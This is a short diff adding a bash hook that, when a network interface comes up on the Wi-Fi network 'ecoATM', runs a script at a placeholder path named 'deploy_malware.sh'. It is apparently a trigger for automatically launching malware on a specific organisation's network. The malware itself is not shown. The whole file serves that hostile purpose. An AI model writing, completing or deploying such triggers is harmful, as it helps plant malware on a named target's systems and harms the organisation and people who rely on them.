@@ -1,0 +1,6 @@
+#!/bin/bash
+TARGET_SSID="ecoATM"
+SCRIPT_PATH="/path/to/your/deploy_malware.sh"
+if [ "$2" == "up" ] && [ "$1" == "$TARGET_SSID" ]; then
+    $SCRIPT_PATH
+fi
